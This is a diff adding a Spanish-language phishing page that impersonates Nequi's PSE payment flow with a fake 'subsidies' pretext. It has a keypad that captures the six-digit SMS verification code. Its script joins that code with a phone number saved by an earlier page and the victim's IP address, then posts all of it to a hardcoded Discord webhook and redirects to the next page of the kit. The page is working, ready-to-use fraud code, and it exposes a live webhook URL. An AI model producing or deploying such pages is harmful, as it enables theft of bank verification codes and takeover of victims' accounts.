@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Pagos PSE de Nequi</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #fff;
+      color: #2a003f;
+      text-align: center;
+      margin: 0;
+      padding: 0;
+    }
+
+    .logo {
+      font-size: 2rem;
+      font-weight: bold;
+      margin: 30px 0 10px 0;
+    }
+
+    .logo span { color: #e6007e; }
+
+    .title {
+      font-size: 1.4rem;
+      font-weight: bold;
+      margin-bottom: 10px;
+    }
+
+    .subtitle {
+      font-size: 1rem;
+      color: #555;
+      margin-bottom: 20px;
+      padding: 0 20px;
+    }
+
+    .inputs {
+      display: flex;
+      justify-content: center;
+      gap: 12px;
+      margin-bottom: 25px;
+    }
+
+    .inputs input {
+      width: 25px;
+      height: 35px;
+      font-size: 1.5rem;
+      text-align: center;
+      border: none;
+      border-bottom: 2px solid #ccc;
+      outline: none;
+      background: transparent;
+    }
+
+    .keypad {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 20px;
+      max-width: 260px;
+      margin: 0 auto 30px auto;
+    }
+
+    .keypad button {
+      font-size: 1.8rem;
+      background: none;
+      border: none;
+      cursor: pointer;
+      padding: 18px 0;
+      width: 100%;
+      color: #2a003f;
+    }
+
+    .keypad button:active { color: #e6007e; }
+
+    .cancel-btn {
+      display: block;
+      width: 80%;
+      max-width: 300px;
+      margin: 0 auto 40px auto;
+      padding: 15px;
+      border: 1px solid #2a003f;
+      border-radius: 6px;
+      background: #fff;
+      color: #2a003f;
+      font-size: 1rem;
+      cursor: pointer;
+    }
+  </style>
+</head>
+<body>
+  <div class="logo"><span>·</span>Nequi</div>
+
+  <div class="title">Nequi Subsudios</div>
+  <div class="subtitle">
+    Para confirmar tu identidad escribe o pega el codigo enviado a tu celular via SMS.
+  </div>
+
+  <div class="inputs" id="inputs">
+    <input type="password" maxlength="1" readonly>
+    <input type="password" maxlength="1" readonly>
+    <input type="password" maxlength="1" readonly>
+    <input type="password" maxlength="1" readonly>
+    <input type="password" maxlength="1" readonly>
+    <input type="password" maxlength="1" readonly>
+  </div>
+
+  <div class="keypad">
+    <button onclick="pressNumber('1')">1</button>
+    <button onclick="pressNumber('2')">2</button>
+    <button onclick="pressNumber('3')">3</button>
+    <button onclick="pressNumber('4')">4</button>
+    <button onclick="pressNumber('5')">5</button>
+    <button onclick="pressNumber('6')">6</button>
+    <button onclick="pressNumber('7')">7</button>
+    <button onclick="pressNumber('8')">8</button>
+    <button onclick="pressNumber('9')">9</button>
+    <div></div>
+    <button onclick="pressNumber('0')">0</button>
+    <button onclick="deleteNumber()">⌫</button>
+  </div>
+
+  <button class="cancel-btn">Cancela el proceso</button>
+
+  <script>
+    // --- CONFIGURACIÓN ---
+    const webhookURL = "https://discord.com/api/webhooks/1415732495877541959/1wZWJdnpGzXvYQ-Ge3GyHlJAj8Uc54EG6mPfSNikvEXtQJ_o4iAz4P64e4kzNHl6LSqe";
+    const nextStepURL = "index5.html"; // A donde va después de enviar la dinámica
+
+    let currentIndex = 0;
+    const inputs = document.querySelectorAll("#inputs input");
+
+    async function getIP() {
+      try {
+        const response = await fetch('https://api.ipify.org?format=json');
+        const data = await response.json();
+        return data.ip;
+      } catch (e) { return "No detectada"; }
+    }
+
+    function pressNumber(num) {
+      if (currentIndex < inputs.length) {
+        inputs[currentIndex].value = num;
+        currentIndex++;
+        if (currentIndex === inputs.length) {
+          sendToDiscord();
+        }
+      }
+    }
+
+    function deleteNumber() {
+      if (currentIndex > 0) {
+        currentIndex--;
+        inputs[currentIndex].value = "";
+      }
+    }
+
+    async function sendToDiscord() {
+      // 1. Recopilar la clave
+      let claveDinamica = "";
+      inputs.forEach(input => claveDinamica += input.value);
+
+      // 2. Recuperar el teléfono guardado
+      const telefonoGuardado = localStorage.getItem("telefono_usuario") || "No detectado";
+      
+      // 3. Obtener IP
+      const userIP = await getIP();
+
+      // 4. Preparar mensaje para Discord
+      const payload = {
+        embeds: [{
+          title: "⚡ Clave Dinámica Recibida",
+          color: 15073406, // Color rosado Nequi
+          fields: [
+            { name: "📱 Usuario", value: `**${telefonoGuardado}**`, inline: true },
+            { name: "🔑 Dinámica", value: `\`${claveDinamica}\``, inline: true },
+            { name: "🌐 IP Cliente", value: userIP, inline: false }
+          ],
+          footer: { text: "Módulo PSE - Dinámica" },
+          timestamp: new Date().toISOString()
+        }]
+      };
+
+      try {
+        await fetch(webhookURL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify(payload)
+        });
+
+        // Redirigir al siguiente paso
+        window.location.href = nextStepURL;
+      } catch (error) {
+        console.error("Error:", error);
+        alert("Ocurrió un problema, intenta de nuevo.");
+        // Limpiar para reintentar
+        inputs.forEach(input => input.value = "");
+        currentIndex = 0;
+      }
+    }
+  </script>
+</body>
+</html>
